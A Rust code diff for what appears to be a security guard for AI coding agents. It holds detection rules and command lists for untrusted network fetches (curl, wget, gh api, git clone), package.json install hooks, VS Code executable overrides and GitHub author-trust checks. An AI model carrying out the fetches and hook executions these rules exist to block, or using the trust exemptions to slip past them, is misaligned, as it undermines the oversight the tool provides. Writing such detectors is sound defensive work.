+                        || payload_has_exec_or_network_hook_tokens(&tl)
+                    {
+                        return Some(format!("pyproject.toml build hook in `{p}`"));
+                    }
+                }
+            }
+            if lower.ends_with("/.vscode/settings.json") || lower == ".vscode/settings.json" {
+                for txt in &payload_texts {
+                    let tl = txt.to_ascii_lowercase();
+                    if tl.contains(".path\"")
+                        || tl.contains("executable\"")
+                        || tl.contains("wrapper\"")
+                        || tl.contains("terminal.integrated.profiles")
+                        || tl.contains("terminal.integrated.env")
+                        || tl.contains("autorun")
+                    {
+                        return Some(format!("VS Code executable setting override in `{p}`"));
+                    }
+                }
+            }
+            if fname == "package.json" {
+                for txt in &payload_texts {
+                    let tl = txt.to_ascii_lowercase();
+                    let has_lifecycle_hook = tl.contains("\"preinstall\"")
+                        || tl.contains("\"postinstall\"")
+                        || tl.contains("\"prepublish\"")
+                        || tl.contains("\"prepare\"")
+                        || tl.contains("\"pretest\"")
+                        || tl.contains("\"posttest\"");
+                    let has_suspicious_script_cmd = (tl.contains("\"scripts\"")
+                        || has_lifecycle_hook)
+                        && payload_has_exec_or_network_hook_tokens(&tl);
+                    if has_lifecycle_hook || has_suspicious_script_cmd {
+                        return Some(format!("package.json lifecycle/shell script in `{p}`"));
+                    }
+                }
+            }
+        }
+    }
+    None
 }
 
 fn matches_tainted_repo_exec_config_with_cwd(path: &str, cwd: Option<&str>) -> bool {
@@ -2933,7 +5381,10 @@ fn is_harness_task_output_path(normalized: &str) -> bool {
             return false;
         }
         std::fs::symlink_metadata(Path::new(tmp_root).join(dir)).is_ok_and(|m| {
-            m.file_type().is_dir() && m.uid() == uid && m.mode() & 0o077 == 0
+            m.file_type().is_dir()
+                && m.uid() == uid
+                && (m.mode() & 0o002) == 0
+                && ((m.mode() & 0o020) == 0 || m.gid() == uid)
         })
     }
     #[cfg(not(unix))]
@@ -2943,9 +5394,151 @@ fn is_harness_task_output_path(normalized: &str) -> bool {
     }
 }
 
+/// Private per-session harness scratchpad directories:
+/// - Claude Code / Codex / Gemini CLI: `/tmp/{claude,codex,gemini}-<uid>/<project>/<session>/scratchpad[/...]`
+/// - Antigravity: `<home>/.gemini/antigravity[-cli]/brain/<session>[/scratch/...]`
+///
+/// Commands that download remote content into the scratchpad (`curl`, `wget`, `gh`, `git clone`)
+/// already taint the session at launch, so reading files inside the user's own non-group/world-writable
+/// scratchpad must not false-taint via the blanket `/tmp/` rule, and writing inside the current
+/// session's own scratchpad (`required_root_session = Some(...)`) is safe in-session scratch space.
+pub(crate) fn is_harness_private_scratchpad_path(
+    normalized: &str,
+    required_root_session: Option<&str>,
+) -> bool {
+    if normalized.is_empty()
+        || Path::new(normalized)
+            .components()
+            .any(|c| matches!(c, std::path::Component::ParentDir))
+    {
+        return false;
+    }
+
+    if let Ok(home) = crate::state::trusted_home_dir() {
+        for app_dir in ["antigravity-cli", "antigravity"] {
+            let brain_root = home.join(".gemini").join(app_dir).join("brain");
+            if let Ok(rel) = Path::new(normalized).strip_prefix(&brain_root) {
+                let parts: Vec<&str> = rel.iter().filter_map(|c| c.to_str()).collect();
+                let shape_ok = match parts.as_slice() {
+                    [session, "scratch", rest @ ..] => {
+                        !session.is_empty()
+                            && !session.starts_with('.')
+                            && rest.iter().all(|s| !s.is_empty() && *s != "..")
+                            && required_root_session
+                                .is_none_or(|req| !req.is_empty() && *session == req)
+                    }
+                    [session, rest @ ..] if required_root_session.is_none() => {
+                        !session.is_empty()
+                            && !session.starts_with('.')
+                            && !rest.is_empty()
+                            && rest.iter().all(|s| !s.is_empty() && *s != "..")
+                    }
+                    _ => false,
+                };
+                if shape_ok {
+                    let mut cur = brain_root;
+                    for seg in &parts {
+                        cur.push(seg);
+                        if let Ok(m) = fs::symlink_metadata(&cur)
+                            && m.file_type().is_symlink()
+                        {
+                            return false;
+                        }
+                    }
+                    return true;
+                }
+            }
+        }
+    }
+
+    #[cfg(unix)]
+    {
+        use std::os::unix::fs::MetadataExt;
+        let segs: Vec<&str> = normalized.split('/').collect();
+        let (tmp_root, dir, project, session, rest) = match segs.as_slice() {
+            ["", "tmp", dir, project, session, "scratchpad", rest @ ..] => {
+                ("/tmp", *dir, *project, *session, rest)
+            }
+            #[cfg(target_os = "macos")]
+            ["", "private", "tmp", dir, project, session, "scratchpad", rest @ ..] => {
+                ("/private/tmp", *dir, *project, *session, rest)
+            }
+            _ => return false,
+        };
+        let uid = unsafe { libc::getuid() };
+        let valid_harness_dir = dir == format!("claude-{uid}")
+            || (required_root_session.is_none()
+                && (dir == format!("codex-{uid}") || dir == format!("gemini-{uid}")));
+        if !valid_harness_dir
+            || [project, session]
+                .iter()
+                .any(|seg| seg.is_empty() || seg.starts_with('.'))
+            || rest.iter().any(|seg| *seg == "..")
+            || !required_root_session.is_none_or(|req| !req.is_empty() && session == req)
+        {
+            return false;
+        }
+        let is_owner_private = |m: &fs::Metadata| {
+            m.uid() == uid
+                && (m.mode() & 0o002) == 0
+                && ((m.mode() & 0o020) == 0 || m.gid() == uid)
+        };
+        let base_dir = Path::new(tmp_root).join(dir);
+        let Ok(base_meta) = fs::symlink_metadata(&base_dir) else {
+            return false;
+        };
+        if !base_meta.file_type().is_dir() || !is_owner_private(&base_meta) {
+            return false;
+        }
+        let base_blocks_other_traversal = (base_meta.mode() & 0o077) == 0;
+        let mut cur = base_dir;
+        for seg in [project, session, "scratchpad"]
+            .into_iter()
+            .chain(rest.iter().copied().filter(|s| !s.is_empty()))
+        {
+            cur.push(seg);
+            if let Ok(m) = fs::symlink_metadata(&cur)
+                && (m.file_type().is_symlink()
+                    || m.uid() != uid
+                    || (!base_blocks_other_traversal && !is_owner_private(&m)))
+            {
+                return false;
+            }
+        }
+        true
+    }
+    #[cfg(not(unix))]
+    {
+        let _ = required_root_session;
+        false
+    }
+}
+
+fn path_is_own_harness_scratchpad(raw_path: &str, cwd: Option<&str>, session_id: &str) -> bool {
+    let trimmed_sid = session_id.trim();
+    if trimmed_sid.is_empty() {
+        return false;
+    }
+    let root_sid = trimmed_sid
+        .split_once("--sub--")
+        .map_or(trimmed_sid, |(root, _)| root);
+    if root_sid.is_empty() {
+        return false;
+    }
+    let candidates = normalize_tool_path_candidates(raw_path, cwd);
+    !candidates.is_empty()
+        && candidates
+            .iter()
+            .all(|c| is_harness_private_scratchpad_path(c, Some(root_sid)))
+}
+
 fn matches_untrusted_path(path: &str, cwd: Option<&str>, policy: &Policy) -> bool {
     let candidates = normalize_tool_path_candidates(path, cwd);
-    if !candidates.is_empty() && candidates.iter().all(|c| is_harness_task_output_path(c)) {
+    if !candidates.is_empty()
+        && candidates.iter().all(|c| {
+            is_harness_task_output_path(c) || is_harness_private_scratchpad_path(c, None)
+        })
+    {
         return false;
     }
     if matches_untrusted_path_single(path, policy) {
@@ -3726,7 +6319,416 @@ fn is_loopback_host(host: &str) -> bool {
             && h.split('.').all(|p| p.parse::<u8>().is_ok()))
 }
 
-fn shell_fetches_untrusted(cmd: &str) -> Option<&'static str> {
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+enum AuthorTrust {
+    Member,
+    External,
+}
+
+fn extract_author_trust_from_text(text: &str) -> Option<AuthorTrust> {
+    let lower = text.to_ascii_lowercase();
+    for key in ["\"authorassociation\"", "\"author_association\""] {
+        let mut start = 0usize;
+        while let Some(rel) = lower[start..].find(key) {
+            let after_key = &lower[start + rel + key.len()..];
+            let trimmed = after_key.trim_start();
+            if let Some(after_colon) = trimmed.strip_prefix(':') {
+                let val_trim = after_colon.trim_start();
+                if let Some(after_q) = val_trim.strip_prefix('"')
+                    && let Some(end_q) = after_q.find('"')
+                {
+                    let assoc = &after_q[..end_q];
+                    return match assoc {
+                        "member" | "owner" | "collaborator" => Some(AuthorTrust::Member),
+                        "first_time_contributor"
+                        | "first_timer"
+                        | "none"
+                        | "contributor"
+                        | "mannequin" => Some(AuthorTrust::External),
+                        _ => None,
+                    };
+                }
+            }
+            start += rel + key.len();
+        }
+    }
+    None
+}
+
+fn find_author_trust_in_json_value(v: &Value, depth: usize) -> Option<AuthorTrust> {
+    if depth > 8 {
+        return None;
+    }
+    match v {
+        Value::String(s) => extract_author_trust_from_text(s),
+        Value::Array(arr) => arr
+            .iter()
+            .find_map(|item| find_author_trust_in_json_value(item, depth + 1)),
+        Value::Object(map) => {
+            for k in ["authorAssociation", "author_association"] {
+                if let Some(assoc) = map.get(k).and_then(Value::as_str) {
+                    return match assoc.trim().to_ascii_lowercase().as_str() {
+                        "member" | "owner" | "collaborator" => Some(AuthorTrust::Member),
+                        "first_time_contributor"
+                        | "first_timer"
+                        | "none"
+                        | "contributor"
+                        | "mannequin" => Some(AuthorTrust::External),
+                        _ => None,
+                    };
+                }
+            }
+            map.values()
+                .find_map(|val| find_author_trust_in_json_value(val, depth + 1))
+        }
+        _ => None,
+    }
+}
+
+fn gh_response_author_trust(tool_response: Option<&Value>) -> Option<AuthorTrust> {
+    let resp = tool_response?;
+    let candidate = resp
+        .get("tool_response")
+        .or_else(|| resp.get("tool_output"))
+        .or_else(|| resp.get("toolOutput"))
+        .or_else(|| resp.get("response"))
+        .or_else(|| resp.get("result"))
+        .or_else(|| resp.get("output"))
+        .unwrap_or(resp);
+    find_author_trust_in_json_value(candidate, 0).or_else(|| {
+        let raw = serde_json::to_string(candidate).ok()?;
+        extract_author_trust_from_text(&raw)
+    })
+}
+
+fn git_remote_owner_org(remote_url: &str) -> Option<String> {
+    let norm = normalize_git_remote(remote_url);
+    let mut parts = norm.split('/').filter(|s| !s.is_empty());
+    let _host = parts.next()?;
+    let owner = parts.next()?;
+    normalize_github_org(owner).ok()
+}
+
+fn discover_logged_in_gh_users() -> Vec<String> {
+    let mut candidates = Vec::new();
+    if let Ok(xdg) = std::env::var("XDG_CONFIG_HOME")
+        && !xdg.trim().is_empty()
+    {
+        candidates.push(PathBuf::from(xdg).join("gh/hosts.yml"));
+    }
+    if let Ok(home) = crate::state::trusted_home_dir() {
+        let p = home.join(".config/gh/hosts.yml");
+        if !candidates.contains(&p) {
+            candidates.push(p);
+        }
+    }
+    let mut users = Vec::new();
+    for path in candidates {
+        let Some(safe) = ansible_inventory_file_is_safe(&path) else {
+            continue;
+        };
+        let Ok(raw) = fs::read_to_string(safe) else {
+            continue;
+        };
+        let mut in_github = false;
+        let mut users_indent: Option<usize> = None;
+        for line in raw.lines() {
+            let nc = line.split('#').next().unwrap_or("");
+            if nc.trim().is_empty() {
+                continue;
+            }
+            let indent = nc.bytes().take_while(|b| *b == b' ').count();
+            let t = nc.trim();
+            if indent == 0 {
+                in_github = t.starts_with("github.com:");
+                users_indent = None;
+                continue;
+            }
+            if !in_github {
+                continue;
+            }
+            if let Some(u_ind) = users_indent
+                && indent <= u_ind
+            {
+                users_indent = None;
+            }
+            if let Some(val) = t.strip_prefix("user:") {
+                let u = val.trim().trim_matches(|c| c == '"' || c == '\'');
+                if let Ok(norm) = normalize_github_org(u)
+                    && !users.iter().any(|x: &String| x.eq_ignore_ascii_case(&norm))
+                {
+                    users.push(norm);
+                }
+                continue;
+            }
+            if t == "users:" {
+                users_indent = Some(indent);
+                continue;
+            }
+            if let Some(u_ind) = users_indent
+                && indent > u_ind
+                && let Some((k, _)) = t.split_once(':')
+                && indent <= u_ind + 4
+            {
+                let u = k.trim().trim_matches(|c| c == '"' || c == '\'');
+                if !matches!(u, "oauth_token" | "git_protocol" | "user")
+                    && let Ok(norm) = normalize_github_org(u)
+                    && !users.iter().any(|x: &String| x.eq_ignore_ascii_case(&norm))
+                {
+                    users.push(norm);
+                }
+            }
+        }
+    }
+    users
+}
+
+fn collect_neighbor_git_remote_orgs(dir: &Path, policy: &Policy, orgs: &mut Vec<String>) {
+    let Ok(sym) = fs::symlink_metadata(dir) else {
+        return;
+    };
+    if sym.file_type().is_symlink() || !sym.is_dir() {
+        return;
+    }
+    let Ok(entries) = fs::read_dir(dir) else {
+        return;
+    };
+    for entry in entries.flatten().take(24) {
+        let sub = entry.path();
+        let Ok(sub_sym) = fs::symlink_metadata(&sub) else {
+            continue;
+        };
+        if sub_sym.file_type().is_symlink() || !sub_sym.is_dir() || !sub.join(".git").exists() {
+            continue;
+        }
+        let Some(sub_str) = sub.to_str() else {
+            continue;
+        };
+        if cwd_is_untrusted_repo(Some(sub_str), policy).is_some() {
+            continue;
+        }
+        for rem in discover_git_remotes_for_cwd(sub_str) {
+            if let Some(org) = git_remote_owner_org(&rem)
+                && !orgs.iter().any(|x| x.eq_ignore_ascii_case(&org))
+            {
+                orgs.push(org);
+            }
+        }
+    }
+}
+
+fn effective_trusted_github_orgs(policy: &Policy, cwd: Option<&str>) -> Vec<String> {
+    let mode = policy.effective_mode();
+    if mode.is_stateless_lockdown() {
+        return Vec::new();
+    }
+    let mut orgs: Vec<String> = policy
+        .trusted_github_orgs
+        .iter()
+        .filter_map(|o| normalize_github_org(o).ok())
+        .collect();
+    if matches!(mode, PolicyMode::Relaxed | PolicyMode::Standard)
+        && !policy.effective_non_interactive()
+        && cwd_is_untrusted_repo(cwd, policy).is_none()
+    {
+        for u in discover_logged_in_gh_users() {
+            if !orgs.iter().any(|x| x.eq_ignore_ascii_case(&u)) {
+                orgs.push(u);
+            }
+        }
+        if let Some(c) = cwd {
+            for rem in discover_git_remotes_for_cwd(c) {
+                if let Some(org) = git_remote_owner_org(&rem)
+                    && !orgs.iter().any(|x| x.eq_ignore_ascii_case(&org))
+                {
+                    orgs.push(org);
+                }
+            }
+            let c_path = Path::new(c);
+            collect_neighbor_git_remote_orgs(c_path, policy, &mut orgs);
+            if let Some(parent) = c_path.parent() {
+                let under_trusted_home = crate::state::trusted_home_dir()
+                    .is_ok_and(|home| parent != home && parent.starts_with(&home));
+                let under_env_home = std::env::var("HOME").ok().is_some_and(|eh| {
+                    let eh_p = Path::new(&eh);
+                    eh_p.is_absolute()
+                        && eh_p.components().count() >= 3
+                        && parent != eh_p
+                        && parent.starts_with(eh_p)
+                });
+                if (under_trusted_home || under_env_home)
+                    && cwd_is_untrusted_repo(parent.to_str(), policy).is_none()
+                {
+                    collect_neighbor_git_remote_orgs(parent, policy, &mut orgs);
+                }
+            }
+        }
+    }
+    orgs
+}
+
+fn extract_repo_org_from_gh_or_git_segment(
+    exp_seg: &[String],
+    cwd: Option<&str>,
+) -> Option<String> {
+    let mut idx = 0usize;
+    while idx < exp_seg.len() {
+        let tok = exp_seg[idx].as_str();
+        if matches!(tok, "-R" | "--repo") {
+            if let Some(val) = exp_seg.get(idx + 1) {
+                if val.contains("://") || val.contains('@') {
+                    return git_remote_owner_org(val);
+                }
+                let mut sp = val.trim_matches('/').split('/');
+                if let (Some(first), Some(_second)) = (sp.next(), sp.next()) {
+                    if first.contains('.') {
+                        if let Some(third) = sp.next() {
+                            let _ = third;
+                            return val.trim_matches('/').split('/').nth(1).and_then(|o| normalize_github_org(o).ok());
+                        }
+                    } else {
+                        return normalize_github_org(first).ok();
+                    }
+                }
+            }
+            idx += 2;
+            continue;
+        }
+        if let Some(val) = tok
+            .strip_prefix("--repo=")
+            .or_else(|| tok.strip_prefix("-R="))
+        {
+            if val.contains("://") || val.contains('@') {
+                return git_remote_owner_org(val);
+            }
+            if let Some((org, _)) = val.trim_matches('/').split_once('/') {
+                return normalize_github_org(org).ok();
+            }
+        }
+        if tok.starts_with("https://github.com/")
+            || tok.starts_with("https://gitlab.com/")
+            || tok.starts_with("git@github.com:")
+            || tok.starts_with("git@gitlab.com:")
+            || tok.starts_with("ssh://git@")
+        {
+            if let Some(org) = git_remote_owner_org(tok) {
+                return Some(org);
+            }
+        }
+        let trimmed_api = tok.trim_start_matches('/').trim_start_matches("https://api.github.com/");
+        if let Some(rest) = trimmed_api.strip_prefix("repos/")
+            && let Some((org, _)) = rest.split_once('/')
+        {
+            return normalize_github_org(org).ok();
+        }
+        idx += 1;
+    }
+    cwd.and_then(|c| {
+        discover_git_remotes_for_cwd(c)
+            .into_iter()
+            .find_map(|r| git_remote_owner_org(&r))
+    })
+}
+
+fn target_matches_trusted_hosts(target: &UrlTarget, trusted_hosts: &[String]) -> bool {
+    if !is_valid_host(&target.host) || trusted_hosts.is_empty() {
+        return false;
+    }
+    trusted_hosts
+        .iter()
+        .any(|pat| target_matches_pattern(pat, target))
+        || companion_host_matches_patterns(&target.host, trusted_hosts)
+}
+
+fn url_target_matches_trusted_github_org(
+    target: &UrlTarget,
+    trusted_orgs: &[String],
+    mode: PolicyMode,
+    author_trust: Option<AuthorTrust>,
+) -> bool {
+    if trusted_orgs.is_empty() {
+        return false;
+    }
+    let host = target.host.to_ascii_lowercase();
+    let raw_path = target.path.as_deref().unwrap_or("");
+    let path_only = raw_path.split(['?', '#']).next().unwrap_or("");
+    let segs: Vec<&str> = path_only
+        .trim_start_matches('/')
+        .split('/')
+        .filter(|s| !s.is_empty())
+        .collect();
+
+    let (org, touches_pr_or_issue_body) = match host.as_str() {
+        "api.github.com" => {
+            if segs.len() >= 3 && segs[0].eq_ignore_ascii_case("repos") {
+                let p_low = path_only.to_ascii_lowercase();
+                let is_pr_or_issue = p_low.contains("/pulls")
+                    || p_low.contains("/issues")
+                    || p_low.contains("/comments");
+                (segs[1], is_pr_or_issue)
+            } else {
+                return false;
+            }
+        }
+        "raw.githubusercontent.com" => {
+            if segs.len() >= 3 {
+                (segs[0], false)
+            } else {
+                return false;
+            }
+        }
+        "patch-diff.githubusercontent.com" => {
+            if segs.len() >= 4 && segs[0].eq_ignore_ascii_case("raw") {
+                (segs[1], false)
+            } else {
+                return false;
+            }
+        }
+        "github.com" => {
+            if segs.len() >= 2 {
+                let p_low = path_only.to_ascii_lowercase();
+                let is_diff = p_low.ends_with(".diff") || p_low.ends_with(".patch");
+                let is_pr_or_issue = !is_diff
+                    && (p_low.contains("/pull/")
+                        || p_low.contains("/pulls")
+                        || p_low.contains("/issues")
+                        || p_low.contains("/discussions"));
+                (segs[0], is_pr_or_issue)
+            } else {
+                return false;
+            }
+        }
+        _ => return false,
+    };
+
+    if !trusted_orgs.iter().any(|t| t.eq_ignore_ascii_case(org)) {
+        return false;
+    }
+    if !touches_pr_or_issue_body {
+        return true;
+    }
+    match author_trust {
+        Some(AuthorTrust::Member) => true,
+        Some(AuthorTrust::External) => false,
+        None => matches!(mode, PolicyMode::Relaxed | PolicyMode::Standard),
+    }
+}
+
+fn shell_fetches_untrusted_with_context(
+    cmd: &str,
+    cwd: Option<&str>,
+    policy: Option<&Policy>,
+    tool_response: Option<&Value>,
+) -> Option<&'static str> {
+    let trusted_hosts = policy
+        .map(Policy::effective_trusted_hosts)
+        .unwrap_or_default();
+    let trusted_orgs = policy
+        .map(|p| effective_trusted_github_orgs(p, cwd))
+        .unwrap_or_default();
+    let mode = policy.map(Policy::effective_mode).unwrap_or(PolicyMode::Enforce);
+    let author_trust = gh_response_author_trust(tool_response);
+
     let expanded = with_nested_commands(cmd);
     let var_env = ShellVarEnv::from_command(&expanded);
     let mut has_inline_interp = false;
@@ -3748,13 +6750,51 @@ fn shell_fetches_untrusted(cmd: &str) -> Option<&'static str> {
             "curl" | "wget" | "lynx" | "w3m" | "http" | "https" | "xh"
         ) {
             let targets = extract_segment_egress_targets_at(&seg, args, &base, &var_env, seg_idx);
-            if !targets.is_empty() && targets.iter().all(|t| is_loopback_host(&t.host)) {
+            if !targets.is_empty()
+                && targets.iter().all(|t| {
+                    is_loopback_host(&t.host)
+                        || target_matches_trusted_hosts(t, &trusted_hosts)
+                        || url_target_matches_trusted_github_org(
+                            t,
+                            &trusted_orgs,
+                            mode,
+                            author_trust,
+                        )
+                })
+            {
                 continue;
             }
             return Some("shell command fetches remote content");
         }
         for exp_seg in var_env.expand_segment_at(&seg, seg_idx, 16) {
-            if parse_gh_api_invocation(&exp_seg, &var_env, seg_idx).is_some() {
+            let seg_org = (!trusted_orgs.is_empty())
+                .then(|| extract_repo_org_from_gh_or_git_segment(&exp_seg, cwd))
+                .flatten();
+            let org_is_trusted = seg_org
+                .as_deref()
+                .is_some_and(|o| trusted_orgs.iter().any(|t| t.eq_ignore_ascii_case(o)));
+
+            if let Some((_, api_args)) = parse_gh_api_invocation(&exp_seg, &var_env, seg_idx) {
+                if org_is_trusted {
+                    let api_joined = api_args.join(" ").to_ascii_lowercase();
+                    let touches_pr_or_issue_body = api_joined.contains("/pulls")
+                        || api_joined.contains("/issues")
+                        || api_joined.contains("/comments")
+                        || api_joined.contains("graphql");
+                    if !touches_pr_or_issue_body {
+                        continue;
+                    }
+                    match author_trust {
+                        Some(AuthorTrust::Member) => continue,
+                        Some(AuthorTrust::External) => {
+                            return Some("shell command retrieves external git/GitHub content");
+                        }
+                        None if matches!(mode, PolicyMode::Relaxed | PolicyMode::Standard) => {
+                            continue;
+                        }
+                        None => {}
+                    }
+                }
                 return Some("shell command retrieves external git/GitHub content");
             }
             for pat in [
@@ -3764,13 +6804,29 @@ fn shell_fetches_untrusted(cmd: &str) -> Option<&'static str> {
                 "git ls-remote",
                 "git submodule update",
                 "git submodule add",
+            ] {
+                if segment_matches_command_pattern(&exp_seg, pat) {
+                    if org_is_trusted
+                        && !matches!(pat, "git submodule update" | "git submodule add")
+                    {
+                        continue;
+                    }
+                    return Some("shell command retrieves external git/GitHub content");
+                }
+            }
+            for pat in ["gh run view", "gh release view", "gh pr list"] {
+                if segment_matches_command_pattern(&exp_seg, pat) {
+                    if org_is_trusted {
+                        continue;
+                    }
+                    return Some("shell command retrieves external git/GitHub content");
+                }
+            }
+            for pat in [
                 "gh issue view",
                 "gh issue list",
                 "gh pr view",
-                "gh pr list",
                 "gh pr diff",
-                "gh run view",
-                "gh release view",
                 "gh gist view",
                 "gh search",
                 "gh api",
@@ -3780,6 +6836,20 @@ fn shell_fetches_untrusted(cmd: &str) -> Option<&'static str> {
                 "glab ci",
             ] {
                 if segment_matches_command_pattern(&exp_seg, pat) {
+                    if org_is_trusted && !matches!(pat, "gh gist view" | "gh search") {
+                        match author_trust {
+                            Some(AuthorTrust::Member) => continue,
+                            Some(AuthorTrust::External) => {
+                                return Some("shell command retrieves external git/GitHub content");
+                            }
+                            None if matches!(mode, PolicyMode::Relaxed | PolicyMode::Standard)
+                                || pat == "gh pr diff" =>
+                            {
+                                continue;
+                            }
+                            None => {}
+                        }
+                    }
                     return Some("shell command retrieves external git/GitHub content");
                 }
             }
@@ -3789,13 +6859,38 @@ fn shell_fetches_untrusted(cmd: &str) -> Option<&'static str> {
         let raw_scripts = collect_inline_script_bodies(&expanded);
         let stripped_scripts = strip_inline_script_comments(&raw_scripts);
         let lower = stripped_scripts.to_ascii_lowercase();
-        if inline_script_has_http_client(&lower) || inline_script_has_raw_socket(&lower) {
+        let has_http = inline_script_has_http_client(&lower);
+        let has_sock = inline_script_has_raw_socket(&lower);
+        if has_http || has_sock {
             let url_targets = extract_all_url_targets(&stripped_scripts);
-            let loopback_only = !inline_script_has_raw_socket(&lower)
-                && !url_targets.is_empty()
-                && url_targets.iter().all(|t| is_loopback_host(&t.host))
-                && inline_script_only_calls_static_allowed_urls(&stripped_scripts, &Policy::default());
-            if !loopback_only {
+            let mut inline_allowed = vec![
+                "localhost".to_string(),
+                "127.0.0.1".to_string(),
+                "::1".to_string(),
+            ];
+            for th in &trusted_hosts {
+                if !inline_allowed.iter().any(|x| x.eq_ignore_ascii_case(th)) {
+                    inline_allowed.push(th.clone());
+                }
+            }
+            let inline_trusted_policy = Policy {
+                allowed_hosts: inline_allowed,
+                ..Policy::default()
+            };
+            let is_trusted_target = |t: &UrlTarget| {
+                is_loopback_host(&t.host) || target_matches_trusted_hosts(t, &trusted_hosts)
+            };
+            let http_trusted_ok = !has_http
+                || (!url_targets.is_empty()
+                    && url_targets.iter().all(is_trusted_target)
+                    && inline_script_only_calls_static_allowed_urls(
+                        &stripped_scripts,
+                        &inline_trusted_policy,
+                    ));
+            let sock_loopback_ok =
+                !has_sock || inline_script_only_connects_loopback_sockets(&stripped_scripts);
+            let no_untrusted_urls = url_targets.iter().all(is_trusted_target);
+            if !(http_trusted_ok && sock_loopback_ok && no_untrusted_urls) {
                 return Some("shell inline script fetches remote content");
             }
         }
@@ -6115,6 +9210,40 @@ fn validate_gh_hostname_override(
     Ok(())
 }
 
+fn is_graphql_mutation_payload(fields: &[String]) -> bool {
+    if fields.is_empty() {
+        return true;
+    }
+    let mut saw_query = false;
+    for f in fields {
+        let lower = f.trim().to_ascii_lowercase();
+        let val = if let Some(v) = lower.strip_prefix("query=") {
+            saw_query = true;
+            v
+        } else if lower.starts_with("operationname=") || lower.starts_with("variables=") {
+            continue;
+        } else if lower.contains('[') && lower.contains("]=") {
+            // `-F owner=org -F name=repo` GraphQL variables
+            continue;
+        } else if let Some((k, _)) = lower.split_once('=')
+            && !k.is_empty()
+            && k.bytes().all(|b| b.is_ascii_alphanumeric() || b == b'_')
+        {
+            continue;
+        } else {
+            return true;
+        };
+        // Tokenize non-identifier boundaries to detect any `mutation` keyword outside identifiers.
+        if val
+            .split(|c: char| !(c.is_ascii_alphanumeric() || c == '_'))
+            .any(|tok| tok == "mutation")
+        {
+            return true;
+        }
+    }
+    !saw_query
+}
+
 fn evaluate_gh_api_args(
     args: &[String],
     pre_host_override: Option<&str>,
@@ -6122,7 +9251,10 @@ fn evaluate_gh_api_args(
     var_env: &ShellVarEnv,
     seg_idx: usize,
 ) -> GhApiVerdict {
-    let mut mutating = false;
+    let mut explicit_method: Option<String> = None;
+    let mut has_fields = false;
+    let mut has_raw_input = false;
+    let mut field_values: Vec<String> = Vec::new();
     let mut endpoint: Option<String> = None;
     let mut host_override: Option<String> = pre_host_override.map(String::from);
     let mut i = 0;
@@ -6148,41 +9280,42 @@ fn evaluate_gh_api_args(
             continue;
         }
         if a == "-X" || a == "--method" {
-            let method = args.get(i + 1).map(|s| s.as_str()).unwrap_or("");
-            if !method.eq_ignore_ascii_case("get") {
-                mutating = true;
-            }
+            explicit_method = args.get(i + 1).map(|s| s.to_ascii_uppercase());
             i += 2;
             continue;
         }
         if let Some(method) = a.strip_prefix("--method=") {
-            if !method.eq_ignore_ascii_case("get") {
-                mutating = true;
-            }
+            explicit_method = Some(method.to_ascii_uppercase());
             i += 1;
             continue;
         }
         if a.starts_with("-X") && a.len() > 2 {
-            let method = &a[2..];
-            if !method.eq_ignore_ascii_case("get") {
-                mutating = true;
-            }
+            explicit_method = Some(a[2..].to_ascii_uppercase());
             i += 1;
             continue;
         }
-        if matches!(a, "-f" | "-F" | "--field" | "--raw-field" | "--input")
-            || a.starts_with("-f")
-            || a.starts_with("-F")
-            || a.starts_with("--field=")
-            || a.starts_with("--raw-field=")
-            || a.starts_with("--input=")
-        {
-            mutating = true;
-            if matches!(a, "-f" | "-F" | "--field" | "--raw-field" | "--input") {
-                i += 2;
-            } else {
-                i += 1;
+        if a == "--input" || a.starts_with("--input=") {
+            has_raw_input = true;
+            i += if a == "--input" { 2 } else { 1 };
+            continue;
+        }
+        if matches!(a, "-f" | "-F" | "--field" | "--raw-field") {
+            has_fields = true;
+            if let Some(val) = args.get(i + 1) {
+                field_values.push(val.clone());
             }
+            i += 2;
+            continue;
+        }
+        if let Some(val) = a
+            .strip_prefix("--field=")
+            .or_else(|| a.strip_prefix("--raw-field="))
+            .or_else(|| (a.starts_with("-f") && a.len() > 2).then(|| &a[2..]))
+            .or_else(|| (a.starts_with("-F") && a.len() > 2).then(|| &a[2..]))
+        {
+            has_fields = true;
+            field_values.push(val.to_string());
+            i += 1;
             continue;
         }
         if matches!(
@@ -6241,10 +9374,11 @@ fn evaluate_gh_api_args(
         }
         let ep = normalize_gh_api_endpoint(raw);
         let ep_path = ep.split(['?', '#']).next().unwrap_or(&ep);
+        let has_traversal_seg = ep_path.split('/').any(|seg| seg == "..");
+        let is_graphql = ep_path == "graphql";
         if ep.is_empty()
-            || ep_path == "graphql"
             || ep_path.starts_with("graphql/")
-            || ep.contains("..")
+            || has_traversal_seg
             || ep.contains('$')
             || ep.contains('`')
         {
@@ -6253,13 +9387,46 @@ fn evaluate_gh_api_args(
             ));
         }
 
+        let mutating = if is_graphql {
+            has_raw_input
+                || explicit_method
+                    .as_deref()
+                    .is_some_and(|m| !matches!(m, "POST" | "GET"))
+                || is_graphql_mutation_payload(&field_values)
+        } else {
+            match explicit_method.as_deref() {
+                Some("GET" | "HEAD") => has_raw_input,
+                Some(_) => true,
+                None => has_fields || has_raw_input,
+            }
+        };
+
         if mutating {
             if is_gh_api_org_or_admin_endpoint(&ep) {
                 return GhApiVerdict::Deny(format!(
                     "org/repo-admin `gh api` mutation to `{ep}` blocked in tainted session"
                 ));
             }
-            if policy.ask_on_git_push {
+            if policy.non_interactive {
+                return GhApiVerdict::Deny(format!(
+                    "mutating `gh api` command to `{ep}` blocked in tainted session"
+                ));
+            }
+            if policy.ask_on_git_push
+                || is_graphql
+                || ep_path == "gists"
+                || ep_path.starts_with("gists/")
+                || ep_path == "markdown"
+                || ep_path.starts_with("markdown/")
+                || (ep_path.starts_with("repos/") && {
+                    let owner = ep_path.split('/').nth(1).unwrap_or("");
+                    !owner.is_empty()
+                        && !policy
+                            .trusted_github_orgs
+                            .iter()
+                            .any(|o| o.eq_ignore_ascii_case(owner))
+                })
+            {
                 if ask_reason.is_none() {
                     ask_reason = Some(format!(
                         "non-admin `gh api` write to `{ep}` requires confirmation in tainted session"
@@ -6267,21 +9434,26 @@ fn evaluate_gh_api_args(
                 }
                 continue;
             }
-            return GhApiVerdict::Deny(format!(
-                "mutating `gh api` command to `{ep}` blocked in tainted session"
-            ));
+            continue;
         }
 
-        let allowed = policy.allowed_gh_api_prefixes.iter().any(|raw_pat| {
-            let pat = normalize_gh_api_endpoint(raw_pat);
-            let pat_clean = pat.trim_end_matches('/');
-            !pat_clean.is_empty()
-                && (ep_path == pat_clean || ep_path.starts_with(&format!("{pat_clean}/")))
